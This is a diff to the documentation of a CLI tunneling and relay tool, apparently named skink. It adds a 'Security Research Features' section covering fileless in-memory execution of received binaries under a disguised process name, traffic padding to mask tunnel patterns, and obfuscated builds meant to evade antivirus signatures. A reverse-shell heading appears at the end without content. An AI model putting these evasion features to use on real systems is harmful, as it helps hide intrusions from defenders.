@@ -44,11 +44,11 @@ Assumed in PATH (else `~/.local/bin/skink`). Project + full docs: `README.md`. D
    - Tunnel HTTP proxy: `8080` (`--tunnel-http-port`)
    - Metrics (optional): `9092`
 
-9. **No suto-generated tokens.** `--token ""` means no auth. Running tunnel without `--token` skips auth entirely.
+9. **No auto-generated tokens.** `--token ""` means no auth. Running tunnel without `--token` skips auth entirely.
 
 10. **Subdomains are lowercase.** Case-insensitive matching now. Use lowercase subdomains in URLs.
 
-11. **New flags:** `--rekey-interval N` (PFS), `--acl-allow`/`--acl-deny` (per-tunnel ACLs), `--adaptive-window` (RTT tuning), `--stun-server` (STUN), `--compress gzip|deflate|none`, `--dns remote|local|both` (SOCKS5 DNS), `--embedded-relay PORT` (P2P fallback), `--audit-log PATH`, `--migrate host:port`.
+11. **New flags:** `--rekey-interval N` (PFS), `--acl-allow`/`--acl-deny` (per-tunnel ACLs), `--adaptive-window` (RTT tuning), `--stun-server` (STUN), `--compress gzip|deflate|none`, `--dns remote|local|both` (SOCKS5 DNS), `--embedded-relay PORT` (P2P fallback), `--migrate host:port`.
 
 ## Command reference
 
@@ -96,9 +96,46 @@ skink --connect http://user:pass@proxy.host:3128 send --relay relay.example:9009
 ```
 Remote DNS is done by the proxy, so `.onion` resolves through Tor. Remember `--transport tcp|wss` (QUIC can't traverse a TCP proxy).
 
-### Noise keypair (for static-auth tunnels)
+### Noise keypair
 ```bash
-skink noise-keygen      # prints a static Noise keypair for `--static-key`/server auth
+skink noise-keygen      # prints a static Noise keypair (Noise_NK server auth; CLI consumption not yet wired)
+```
+
+## Security Research Features
+
+### In-memory execution (--memexec)
+Receive a binary and execute it directly from memory (no disk artifact on Linux):
+```bash
+skink receive --code XXX --memexec --yes
+```
+Linux uses memfd_create + execveat. The process appears as `/memfd:ld-linux.so.2` in /proc.
+
+### Container memory limit (--memlimit)
+Set Go soft memory limit to prevent OOM in containers:
+```bash
+skink relay --memlimit 256
+# or env: SKINK_MEMLIMIT=256
+```
+
+### Dummy traffic padding (--dummy-traffic)
+Inject periodic dummy heartbeat messages to mask tunnel traffic patterns:
+```bash
+skink tunnel --server relay:9090 --type tcp --local :22 --dummy-traffic 30s
+```
+
+### garble obfuscated builds
+Build with symbol obfuscation for reduced AV signature matching:
+```bash
+make garble          # full obfuscated build
+make garble-tunnel   # tunnel-only
+make garble-release  # cross-compile all platforms
+```
+Uses `-literals -tiny -seed=random` flags.
+
+### PGO optimized builds
+Profile-guided optimization for 2-14% runtime improvement:
+```bash
+make build-pgo  # requires ./default.pgo profile
 ```
 
 ## Reverse shell pattern (brief)
